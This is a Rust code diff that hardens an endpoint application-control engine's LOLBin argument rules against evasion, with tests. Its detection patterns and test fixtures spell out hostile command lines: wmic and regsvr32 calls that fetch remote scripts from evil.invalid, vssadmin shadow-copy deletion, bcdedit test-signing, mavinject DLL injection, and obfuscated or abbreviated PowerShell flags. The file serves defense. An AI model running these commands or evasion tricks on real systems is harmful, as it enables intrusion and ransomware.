@@ -174,13 +174,42 @@ fn ps_host() -> Match {
         crit(
             Field::MetaOriginalFilename,
             Operator::Equals,
-            &["PowerShell.EXE", "pwsh.exe", "pwsh.dll"],
+            &[
+                "PowerShell.EXE",
+                "PowerShell_ISE.exe",
+                "pwsh.exe",
+                "pwsh.dll",
+            ],
         ),
         crit(
             Field::PathFileName,
-            Operator::Equals,
-            &["powershell.exe", "pwsh.exe"],
+            Operator::Wildcard,
+            &[
+                "powershell.exe",
+                "powershell_ise.exe",
+                "pwsh.exe",
+                "powers~*.exe",
+                "power~*.exe",
+                "powe~*.exe",
+                "pwsh~*.exe",
+            ],
         ),
+    ])
+}
+
+fn image_match(names: &[&str]) -> Match {
+    Match::Any(vec![
+        crit(Field::PathFileName, Operator::Equals, names),
+        crit(Field::MetaOriginalFilename, Operator::Equals, names),
+    ])
+}
+
+/// Matches a normalised token/substring across tokenised `process.argv`
+/// (quotes stripped, whitespace split) as well as raw `process.command_line`.
+fn cmdline_or_argv_contains(needles: &[&str]) -> Match {
+    Match::Any(vec![
+        crit(Field::ProcessArgv, Operator::Contains, needles),
+        crit(Field::ProcessCommandLine, Operator::Contains, needles),
     ])
 }
 
@@ -223,7 +252,22 @@ pub fn builtin_argument_rules() -> Vec<ManagedArgumentRule> {
                 crit(
                     Field::ProcessParam,
                     Operator::Wildcard,
-                    &["Version=2", "Version=2.*"],
+                    &[
+                        "Version=2",
+                        "Version=2.*",
+                        "v=2",
+                        "v=2.*",
+                        "ve=2",
+                        "ve=2.*",
+                        "ver=2",
+                        "ver=2.*",
+                        "vers=2",
+                        "vers=2.*",
+                        "versi=2",
+                        "versi=2.*",
+                        "versio=2",
+                        "versio=2.*",
+                    ],
                 ),
             ]),
         },
@@ -238,7 +282,27 @@ pub fn builtin_argument_rules() -> Vec<ManagedArgumentRule> {
             false_positive_note: "Some RMM and management agents use -EncodedCommand under SYSTEM/admin tokens; scoped to non-admins.".to_owned(),
             match_: Match::All(vec![
                 ps_host(),
-                crit(Field::ProcessParam, Operator::Equals, &["EncodedCommand"]),
+                crit(
+                    Field::ProcessParam,
+                    Operator::Equals,
+                    &[
+                        "EncodedCommand",
+                        "e",
+                        "ec",
+                        "en",
+                        "enc",
+                        "enco",
+                        "encod",
+                        "encode",
+                        "encoded",
+                        "encodedc",
+                        "encodedco",
+                        "encodedcom",
+                        "encodedcomm",
+                        "encodedcomma",
+                        "encodedcomman",
+                    ],
+                ),
                 crit(Field::UserIsAdmin, Operator::IsFalse, &[]),
             ]),
         },
@@ -253,13 +317,46 @@ pub fn builtin_argument_rules() -> Vec<ManagedArgumentRule> {
             false_positive_note: "Defaults to audit; legitimate update checks may invoke Invoke-WebRequest hidden.".to_owned(),
             match_: Match::All(vec![
                 ps_host(),
-                crit(Field::ProcessParam, Operator::Equals, &["NoProfile"]),
                 crit(
                     Field::ProcessParam,
                     Operator::Equals,
-                    &["WindowStyle=Hidden", "WindowStyle=1"],
+                    &["NoProfile", "nop", "nopr", "nopro", "noprof", "noprofi", "noprofil"],
+                ),
+                crit(
+                    Field::ProcessParam,
+                    Operator::Equals,
+                    &[
+                        "WindowStyle=Hidden",
+                        "WindowStyle=1",
+                        "w=Hidden",
+                        "w=1",
+                        "wi=Hidden",
+                        "wi=1",
+                        "win=Hidden",
+                        "win=1",
+                        "wind=Hidden",
+                        "wind=1",
+                        "windo=Hidden",
+                        "windo=1",
+                        "window=Hidden",
+                        "window=1",
+                        "windows=Hidden",
+                        "windows=1",
+                        "windowst=Hidden",
+                        "windowst=1",
+                        "windowsty=Hidden",
+                        "windowsty=1",
+                        "windowstyl=Hidden",
+                        "windowstyl=1",
+                    ],
                 ),
                 Match::Any(vec![
+                    crit(
+                        Field::ProcessArgv,
+                        Operator::Contains,
+                        &["DownloadString", "Invoke-WebRequest", "Net.WebClient", "http://", "https://"],
+                    ),
+                    crit(Field::ProcessArgv, Operator::Equals, &["iwr"]),
                     crit(
                         Field::ProcessCommandLine,
                         Operator::Contains,
@@ -287,7 +384,18 @@ pub fn builtin_argument_rules() -> Vec<ManagedArgumentRule> {
                 crit(
                     Field::ProcessParam,
                     Operator::Equals,
-                    &["ExecutionPolicy=Bypass", "ExecutionPolicy=Unrestricted"],
+                    &[
+                        "ExecutionPolicy=Bypass",
+                        "ExecutionPolicy=Unrestricted",
+                        "ep=Bypass",
+                        "ep=Unrestricted",
+                        "ex=Bypass",
+                        "ex=Unrestricted",
+                        "exe=Bypass",
+                        "exe=Unrestricted",
+                        "exec=Bypass",
+                        "exec=Unrestricted",
+                    ],
                 ),
                 office_or_browser.clone(),
             ]),
@@ -302,12 +410,15 @@ pub fn builtin_argument_rules() -> Vec<ManagedArgumentRule> {
             default_enforce: true,
             false_positive_note: "Targets cmd /c chaining into powershell, mshta, or certutil from office/browser parents.".to_owned(),
             match_: Match::All(vec![
-                crit(Field::PathFileName, Operator::Equals, &["cmd.exe"]),
-                crit(
-                    Field::ProcessCommandLine,
-                    Operator::Contains,
-                    &["powershell", "pwsh", "mshta", "certutil"],
-                ),
+                image_match(&["cmd.exe"]),
+                cmdline_or_argv_contains(&[
+                    "powershell",
+                    "pwsh",
+                    "powers~",
+                    "pwsh~",
+                    "mshta",
+                    "certutil",
+                ]),
                 office_or_browser,
             ]),
         },
@@ -321,11 +432,7 @@ pub fn builtin_argument_rules() -> Vec<ManagedArgumentRule> {
             default_enforce: true,
             false_positive_note: "Stops executing arbitrary extensions (.txt) as JScript/VBScript via cscript/wscript //E:.".to_owned(),
             match_: Match::All(vec![
-                crit(
-                    Field::PathFileName,
-                    Operator::Equals,
-                    &["wscript.exe", "cscript.exe"],
-                ),
+                image_match(&["wscript.exe", "cscript.exe"]),
                 crit(Field::ProcessParam, Operator::StartsWith, &["E="]),
             ]),
         },
@@ -339,7 +446,7 @@ pub fn builtin_argument_rules() -> Vec<ManagedArgumentRule> {
             default_enforce: true,
             false_positive_note: "Legitimate PKI admins rarely pass -urlcache/-verifyctl/-decode on workstations.".to_owned(),
             match_: Match::All(vec![
-                crit(Field::PathFileName, Operator::Equals, &["certutil.exe"]),
+                image_match(&["certutil.exe"]),
                 crit(
                     Field::ProcessParam,
                     Operator::Equals,
@@ -357,7 +464,7 @@ pub fn builtin_argument_rules() -> Vec<ManagedArgumentRule> {
             default_enforce: true,
             false_positive_note: "BITS CLI is deprecated; use signed updaters or PowerShell BITS cmdlets.".to_owned(),
             match_: Match::All(vec![
-                crit(Field::PathFileName, Operator::Equals, &["bitsadmin.exe"]),
+                image_match(&["bitsadmin.exe"]),
                 crit(Field::ProcessParam, Operator::Equals, &["transfer", "addfile"]),
             ]),
         },
@@ -371,12 +478,24 @@ pub fn builtin_argument_rules() -> Vec<ManagedArgumentRule> {
             default_enforce: true,
             false_positive_note: "Remote COM scriptlets loaded via regsvr32 /i:http* are virtually never legitimate.".to_owned(),
             match_: Match::All(vec![
-                crit(Field::PathFileName, Operator::Equals, &["regsvr32.exe"]),
-                crit(
-                    Field::ProcessCommandLine,
-                    Operator::Contains,
-                    &["/i:http", "-i:http", "scrobj.dll"],
-                ),
+                image_match(&["regsvr32.exe"]),
+                Match::Any(vec![
+                    crit(
+                        Field::ProcessParam,
+                        Operator::StartsWith,
+                        &["i=http://", "i=https://", "i=ftp://"],
+                    ),
+                    crit(
+                        Field::ProcessArgv,
+                        Operator::Contains,
+                        &["/i:http", "-i:http", "scrobj.dll"],
+                    ),
+                    crit(
+                        Field::ProcessCommandLine,
+                        Operator::Contains,
+                        &["/i:http", "-i:http", "scrobj.dll"],
+                    ),
+                ]),
             ]),
         },
         ManagedArgumentRule {
@@ -389,18 +508,14 @@ pub fn builtin_argument_rules() -> Vec<ManagedArgumentRule> {
             default_enforce: true,
             false_positive_note: "Blocks javascript:, url.dll,FileProtocolHandler, advpack.dll,LaunchINFSection, zipfldr.dll,RouteTheCall, pcwutl.dll,LaunchApplication.".to_owned(),
             match_: Match::All(vec![
-                crit(Field::PathFileName, Operator::Equals, &["rundll32.exe"]),
-                crit(
-                    Field::ProcessCommandLine,
-                    Operator::Contains,
-                    &[
-                        "javascript:",
-                        "FileProtocolHandler",
-                        "LaunchINFSection",
-                        "RouteTheCall",
-                        "LaunchApplication",
-                    ],
-                ),
+                image_match(&["rundll32.exe"]),
+                cmdline_or_argv_contains(&[
+                    "javascript:",
+                    "FileProtocolHandler",
+                    "LaunchINFSection",
+                    "RouteTheCall",
+                    "LaunchApplication",
+                ]),
             ]),
         },
         ManagedArgumentRule {
@@ -413,12 +528,29 @@ pub fn builtin_argument_rules() -> Vec<ManagedArgumentRule> {
             default_enforce: true,
             false_positive_note: "Blocks WMIC process creation and remote XSL script execution.".to_owned(),
             match_: Match::All(vec![
-                crit(Field::PathFileName, Operator::Equals, &["wmic.exe"]),
-                crit(
-                    Field::ProcessCommandLine,
-                    Operator::Contains,
-                    &["process call create", "/format:http", "-format:http"],
-                ),
+                image_match(&["wmic.exe"]),
+                Match::Any(vec![
+                    Match::All(vec![
+                        crit(Field::ProcessArgv, Operator::Equals, &["process"]),
+                        crit(Field::ProcessArgv, Operator::Equals, &["call"]),
+                        crit(Field::ProcessArgv, Operator::Equals, &["create"]),
+                    ]),
+                    crit(
+                        Field::ProcessParam,
+                        Operator::StartsWith,
+                        &["format=http://", "format=https://", "format=ftp://"],
+                    ),
+                    crit(
+                        Field::ProcessArgv,
+                        Operator::Contains,
+                        &["/format:http", "-format:http"],
+                    ),
+                    crit(
+                        Field::ProcessCommandLine,
+                        Operator::Contains,
+                        &["process call create", "/format:http", "-format:http"],
+                    ),
+                ]),
             ]),
         },
         ManagedArgumentRule {
@@ -431,7 +563,7 @@ pub fn builtin_argument_rules() -> Vec<ManagedArgumentRule> {
             default_enforce: false,
             false_positive_note: "Audit by default; legacy log-cleanup batch jobs occasionally use forfiles /c.".to_owned(),
             match_: Match::All(vec![
-                crit(Field::PathFileName, Operator::Equals, &["forfiles.exe"]),
+                image_match(&["forfiles.exe"]),
                 crit(Field::ProcessParam, Operator::Equals, &["c"]),
             ]),
         },
@@ -446,36 +578,42 @@ pub fn builtin_argument_rules() -> Vec<ManagedArgumentRule> {
             false_positive_note: "Blocks ransomware shadow-copy deletion, test-signing tampering, and minifilter unload.".to_owned(),
             match_: Match::Any(vec![
                 Match::All(vec![
-                    crit(Field::PathFileName, Operator::Equals, &["bcdedit.exe"]),
-                    crit(
-                        Field::ProcessCommandLine,
-                        Operator::Contains,
-                        &["testsigning", "nointegritychecks"],
-                    ),
+                    image_match(&["bcdedit.exe"]),
+                    cmdline_or_argv_contains(&["testsigning", "nointegritychecks"]),
                 ]),
                 Match::All(vec![
-                    crit(
-                        Field::PathFileName,
-                        Operator::Equals,
-                        &["vssadmin.exe", "wbadmin.exe"],
-                    ),
-                    crit(
-                        Field::ProcessCommandLine,
-                        Operator::Contains,
-                        &["delete shadows", "delete catalog"],
-                    ),
+                    image_match(&["vssadmin.exe", "wbadmin.exe"]),
+                    Match::Any(vec![
+                        Match::All(vec![
+                            crit(Field::ProcessArgv, Operator::Equals, &["delete"]),
+                            crit(Field::ProcessArgv, Operator::Equals, &["shadows", "catalog"]),
+                        ]),
+                        crit(
+                            Field::ProcessCommandLine,
+                            Operator::Contains,
+                            &["delete shadows", "delete catalog"],
+                        ),
+                    ]),
                 ]),
                 Match::All(vec![
-                    crit(Field::PathFileName, Operator::Equals, &["fltmc.exe"]),
-                    crit(Field::ProcessCommandLine, Operator::Contains, &["unload"]),
+                    image_match(&["fltmc.exe"]),
+                    cmdline_or_argv_contains(&["unload"]),
                 ]),
                 Match::All(vec![
-                    crit(Field::PathFileName, Operator::Equals, &["mavinject.exe"]),
-                    crit(Field::ProcessCommandLine, Operator::Contains, &["injectrunning"]),
+                    image_match(&["mavinject.exe"]),
+                    Match::Any(vec![
+                        crit(Field::ProcessParam, Operator::Equals, &["injectrunning"]),
+                        crit(Field::ProcessArgv, Operator::Contains, &["injectrunning"]),
+                        crit(
+                            Field::ProcessCommandLine,
+                            Operator::Contains,
+                            &["injectrunning"],
+                        ),
+                    ]),
                 ]),
                 Match::All(vec![
-                    crit(Field::PathFileName, Operator::Equals, &["odbcconf.exe"]),
-                    crit(Field::ProcessCommandLine, Operator::Contains, &["regsvr"]),
+                    image_match(&["odbcconf.exe"]),
+                    cmdline_or_argv_contains(&["regsvr"]),
                 ]),
             ]),
         },
@@ -490,20 +628,17 @@ pub fn builtin_argument_rules() -> Vec<ManagedArgumentRule> {
             false_positive_note: "Audit by default, recommended block; catches clipboard-pasted Run-dialog attacks.".to_owned(),
             match_: Match::All(vec![
                 crit(Field::CreatorFileName, Operator::Equals, &["explorer.exe"]),
-                crit(
-                    Field::PathFileName,
-                    Operator::Equals,
-                    &[
-                        "powershell.exe",
-                        "pwsh.exe",
-                        "cmd.exe",
-                        "mshta.exe",
-                        "curl.exe",
-                        "conhost.exe",
-                    ],
-                ),
+                Match::Any(vec![
+                    ps_host(),
+                    image_match(&["cmd.exe", "mshta.exe", "curl.exe", "conhost.exe"]),
+                ]),
                 Match::Any(vec![
                     crit(Field::ProcessParam, Operator::Equals, &["EncodedCommand"]),
+                    crit(
+                        Field::ProcessArgv,
+                        Operator::Contains,
+                        &["--headless", "http://", "https://", "iex", "DownloadString"],
+                    ),
                     crit(
                         Field::ProcessCommandLine,
                         Operator::Contains,
@@ -702,5 +837,250 @@ mod tests {
             crate::decision::TraceId([0; 16]),
         );
         assert!(d.outcome().stops());
+    }
+
+    #[test]
+    fn powershell_83_short_name_and_renamed_original_filename_cannot_bypass_rules() {
+        use base64::Engine as _;
+        let payload = "Write-Host 'test'";
+        let utf16: Vec<u8> = payload.encode_utf16().flat_map(u16::to_le_bytes).collect();
+        let b64 = base64::engine::general_purpose::STANDARD.encode(&utf16);
+
+        let rs = builtin_argument_rule_set();
+        let doc = PolicyDocument {
+            schema_version: schema::CURRENT,
+            policy: Policy {
+                id: PolicyId::from(stable_uuid(0x700, 3)),
+                name: "PS Short Name & Renamed Test".to_owned(),
+                description: None,
+                revision: 1,
+                precedence_model: PrecedenceModel::DenyWins,
+                precedence_options: Default::default(),
+                mode: Mode::Enforce,
+                mode_options: Default::default(),
+                settings: PolicySettings::default(),
+                unknown: Default::default(),
+                governance: Default::default(),
+                perf: Default::default(),
+                exclusions: Default::default(),
+                rule_sets: vec![rs.id],
+                scope: None,
+                rule_set_scopes: Vec::new(),
+                location_profiles: Vec::new(),
+                confirm_permit_all: None,
+                metadata: Metadata::default(),
+            },
+            rule_sets: vec![rs],
+        }
+        .validate()
+        .expect("valid policy");
+        let eval = Evaluator::new(&doc).expect("compiles");
+        let vars = PathVariables::new();
+
+        // 1. 8.3 short name `POWERS~1.EXE` with `-v 2` (even without MetaOriginalFilename).
+        let short_ps_facts = ObjectFacts::new().with_path(PathFact::new(
+            r"C:\Windows\System32\WindowsPowerShell\v1.0\POWERS~1.EXE",
+            &VolumeMap::default(),
+        ));
+        let mut ctx_short_v2 = EvaluationContext::new();
+        ctx_short_v2.user.is_admin = Some(true);
+        ctx_short_v2.process = ProcessContext::with_command_line("POWERS~1.EXE -v 2 -c whoami");
+        let d = eval.evaluate(
+            &Subject {
+                object_type: ObjectType::Executable,
+                facts: &short_ps_facts,
+                variables: &vars,
+                context: &ctx_short_v2,
+            },
+            crate::decision::TraceId([0; 16]),
+        );
+        assert!(d.outcome().stops(), "POWERS~1.EXE -v 2 must be blocked");
+
+        // 2. 8.3 short name `PWSH~1.EXE` with `-eNc` for non-admin.
+        let short_pwsh_facts = ObjectFacts::new().with_path(PathFact::new(
+            r"C:\Program Files\PowerShell\7\PWSH~1.EXE",
+            &VolumeMap::default(),
+        ));
+        let mut ctx_short_enc = EvaluationContext::new();
+        ctx_short_enc.user.is_admin = Some(false);
+        ctx_short_enc.process = ProcessContext::with_command_line(format!("PWSH~1.EXE -eNc {b64}"));
+        assert_eq!(
+            ctx_short_enc.process.decoded_command_line.as_deref(),
+            Some(payload)
+        );
+        let d = eval.evaluate(
+            &Subject {
+                object_type: ObjectType::Executable,
+                facts: &short_pwsh_facts,
+                variables: &vars,
+                context: &ctx_short_enc,
+            },
+            crate::decision::TraceId([0; 16]),
+        );
+        assert!(d.outcome().stops(), "PWSH~1.EXE -eNc must be blocked");
+
+        // 3. Renamed binary matched via MetaOriginalFilename (`PowerShell.EXE` and `pwsh.dll`),
+        //    both with and without `image_hint`.
+        let renamed_ps_facts = ObjectFacts::new()
+            .with(Field::MetaOriginalFilename, "PowerShell.EXE")
+            .with_path(PathFact::new(r"C:\Temp\mytool.exe", &VolumeMap::default()));
+        for ctx_proc in [
+            ProcessContext::with_command_line_for_image(
+                r"C:\Temp\mytool.exe -v 2 -c whoami",
+                Some("PowerShell.EXE"),
+            ),
+            ProcessContext::with_command_line(r"C:\Temp\mytool.exe -ver 2.0 -c whoami"),
+        ] {
+            let mut ctx = EvaluationContext::new();
+            ctx.user.is_admin = Some(true);
+            ctx.process = ctx_proc;
+            let d = eval.evaluate(
+                &Subject {
+                    object_type: ObjectType::Executable,
+                    facts: &renamed_ps_facts,
+                    variables: &vars,
+                    context: &ctx,
+                },
+                crate::decision::TraceId([0; 16]),
+            );
+            assert!(
+                d.outcome().stops(),
+                "renamed powershell -v 2 must be blocked"
+            );
+        }
+
+        let renamed_pwsh_facts = ObjectFacts::new()
+            .with(Field::MetaOriginalFilename, "pwsh.dll")
+            .with_path(PathFact::new(r"C:\Temp\mytool.exe", &VolumeMap::default()));
+        for ctx_proc in [
+            ProcessContext::with_command_line_for_image(
+                format!(r"C:\Temp\mytool.exe -eNc {b64}"),
+                Some("pwsh.dll"),
+            ),
+            ProcessContext::with_command_line(format!("C:\\Temp\\mytool.exe \u{2013}ec {b64}")),
+        ] {
+            let mut ctx = EvaluationContext::new();
+            ctx.user.is_admin = Some(false);
+            ctx.process = ctx_proc;
+            let d = eval.evaluate(
+                &Subject {
+                    object_type: ObjectType::Executable,
+                    facts: &renamed_pwsh_facts,
+                    variables: &vars,
+                    context: &ctx,
+                },
+                crate::decision::TraceId([0; 16]),
+            );
+            assert!(d.outcome().stops(), "renamed pwsh -enc must be blocked");
+        }
+    }
+
+    #[test]
+    fn lolbin_rules_resist_whitespace_quote_and_unicode_dash_obfuscation() {
+        let rs = builtin_argument_rule_set();
+        let doc = PolicyDocument {
+            schema_version: schema::CURRENT,
+            policy: Policy {
+                id: PolicyId::from(stable_uuid(0x700, 4)),
+                name: "LOLBin Obfuscation Test".to_owned(),
+                description: None,
+                revision: 1,
+                precedence_model: PrecedenceModel::DenyWins,
+                precedence_options: Default::default(),
+                mode: Mode::Enforce,
+                mode_options: Default::default(),
+                settings: PolicySettings::default(),
+                unknown: Default::default(),
+                governance: Default::default(),
+                perf: Default::default(),
+                exclusions: Default::default(),
+                rule_sets: vec![rs.id],
+                scope: None,
+                rule_set_scopes: Vec::new(),
+                location_profiles: Vec::new(),
+                confirm_permit_all: None,
+                metadata: Metadata::default(),
+            },
+            rule_sets: vec![rs],
+        }
+        .validate()
+        .expect("valid policy");
+        let eval = Evaluator::new(&doc).expect("compiles");
+        let vars = PathVariables::new();
+
+        let cases: &[(&str, &str)] = &[
+            (
+                r"C:\Windows\System32\wbem\wmic.exe",
+                "wmic.exe   process\t  call   create calc.exe",
+            ),
+            (
+                r"C:\Windows\System32\wbem\wmic.exe",
+                r#"wmic.exe "process" "call" "create" calc.exe"#,
+            ),
+            (
+                r"C:\Windows\System32\wbem\wmic.exe",
+                "wmic.exe os get /format:\"http://evil.invalid/x.xsl\"",
+            ),
+            (
+                r"C:\Windows\System32\wbem\wmic.exe",
+                "wmic.exe os get \u{2013}format:https://evil.invalid/x.xsl",
+            ),
+            (
+                r"C:\Windows\System32\regsvr32.exe",
+                r#"regsvr32.exe /s /u /i:"http://evil.invalid/a.sct" foo.dll"#,
+            ),
+            (
+                r"C:\Windows\System32\regsvr32.exe",
+                "regsvr32.exe /s /u \u{2013}i:http://evil.invalid/a.sct foo.dll",
+            ),
+            (
+                r"C:\Windows\System32\regsvr32.exe",
+                r#"regsvr32.exe /s /u "scrobj"."dll""#,
+            ),
+            (
+                r"C:\Windows\System32\rundll32.exe",
+                r#"rundll32.exe "url.dll,File""ProtocolHandler" calc.exe"#,
+            ),
+            (
+                r"C:\Windows\System32\vssadmin.exe",
+                "vssadmin.exe delete\t  shadows /all /quiet",
+            ),
+            (
+                r"C:\Windows\System32\vssadmin.exe",
+                r#"vssadmin.exe "delete" "shadows" /all"#,
+            ),
+            (
+                r"C:\Windows\System32\bcdedit.exe",
+                r#"bcdedit.exe /set "test""signing" on"#,
+            ),
+            (
+                r"C:\Windows\System32\fltmc.exe",
+                r#"fltmc.exe "un""load" minifilter"#,
+            ),
+            (
+                r"C:\Windows\System32\mavinject.exe",
+                r#"mavinject.exe 1234 /"inject""running" evil.dll"#,
+            ),
+            (
+                r"C:\Windows\System32\odbcconf.exe",
+                r#"odbcconf.exe /a "{reg""svr evil.dll}""#,
+            ),
+        ];
+
+        for &(path, cmd) in cases {
+            let facts = ObjectFacts::new().with_path(PathFact::new(path, &VolumeMap::default()));
+            let mut ctx = EvaluationContext::new();
+            ctx.process = ProcessContext::with_command_line(cmd);
+            let d = eval.evaluate(
+                &Subject {
+                    object_type: ObjectType::Executable,
+                    facts: &facts,
+                    variables: &vars,
+                    context: &ctx,
+                },
+                crate::decision::TraceId([0; 16]),
+            );
+            assert!(d.outcome().stops(), "expected block for `{cmd}` -> {d:?}");
+        }
     }
 }
